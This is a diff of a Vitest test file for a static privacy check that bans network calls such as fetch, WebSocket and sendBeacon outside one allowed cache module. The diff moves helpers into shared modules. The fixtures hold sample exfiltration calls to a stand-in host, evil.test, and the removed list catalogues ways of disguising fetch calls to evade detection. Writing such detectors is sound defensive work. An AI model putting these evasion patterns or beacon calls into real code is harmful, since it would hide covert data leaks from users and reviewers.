@@ -1,14 +1,11 @@
 import { parseSync } from "oxc-parser";
 import { describe, expect, it } from "vitest";
+import { parseSource } from "../shared/ast.mjs";
+import { FETCH_EVASIONS } from "../shared/vitest/evasions.mjs";
 import { checkPrivacyNoninterference } from "./privacy.mjs";
 
 const OPFS = "src/features/ocr/api/cache/opfs.ts";
 const MODEL = "src/entities/x/model/a.ts";
-
-function parseFixture(rel, code) {
-  const { program } = parseSync(rel, code, { sourceType: "module" });
-  return { rel, program };
-}
 
 function run(code, rel = "src/shared/api/x/a.tsx") {
   const { program, errors } = parseSync(rel, code, { sourceType: "module" });
@@ -21,28 +18,6 @@ function expectAllRejected(codes, rel) {
     expect(run(code, rel).length, code).toBeGreaterThan(0);
   }
 }
-
-const FETCH_EVASIONS = [
-  "globalThis.fetch(u);",
-  "window.fetch(u);",
-  "self.window.fetch(u);",
-  'globalThis["fetch"](u);',
-  "document.defaultView.fetch(u);",
-  "const f = fetch; f(u);",
-  "const { fetch: f } = globalThis; f(u);",
-  "let f; ({ fetch: f } = window);",
-  "function g({ fetch: f } = globalThis) { f(u); }",
-  "fetch.call(undefined, u);",
-  "urls.map(fetch);",
-  "(fetch)(u);",
-  "(0, fetch)(u);",
-  "fetch!(u);",
-  "(fetch as F)(u);",
-  "fetch?.(u);",
-  "const api = { fetch };",
-  "declare const fetch: F; fetch(u);",
-  "{ const fetch = 1; } fetch(u);",
-];
 
 /** [code, text the reported error must contain] */
 const FORBIDDEN = [
@@ -62,14 +37,14 @@ const FORBIDDEN = [
 
 describe("security/privacy.mjs", () => {
   it("enforces noninterference (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
-    const unauthorizedFetch = parseFixture("src/app/api/leak.ts", 'fetch("https://evil.test");');
-    const postInOpfs = parseFixture(
+    const unauthorizedFetch = parseSource("src/app/api/leak.ts", 'fetch("https://evil.test");');
+    const postInOpfs = parseSource(
       "src/features/ocr/api/cache/opfs.ts",
       'fetch(url, { method: "POST", body: "secret", credentials: "omit" });',
     );
-    const ws = parseFixture("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
-    const beacon = parseFixture("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
-    const safeOpfs = parseFixture(
+    const ws = parseSource("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
+    const beacon = parseSource("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
+    const safeOpfs = parseSource(
       "src/features/ocr/api/cache/opfs.ts",
       'fetch(url, { mode: "cors", credentials: "omit" });',
     );
@@ -82,7 +57,7 @@ describe("security/privacy.mjs", () => {
 
   it("reports every value it matches on when the code uses it", () => {
     for (const [code, expected] of FORBIDDEN) {
-      const errors = checkPrivacyNoninterference([parseFixture(MODEL, code)], []);
+      const errors = checkPrivacyNoninterference([parseSource(MODEL, code)], []);
       expect(
         errors.some((error) => error.includes(expected)),
         `${code} -> ${errors}`,
@@ -95,7 +70,7 @@ describe("security/privacy.mjs", () => {
       'const has = typeof XMLHttpRequest !== "undefined";',
       'const has = typeof fetch === "function";',
     ]) {
-      expect(checkPrivacyNoninterference([parseFixture(MODEL, code)], []), code).toEqual([]);
+      expect(checkPrivacyNoninterference([parseSource(MODEL, code)], []), code).toEqual([]);
     }
   });
 });
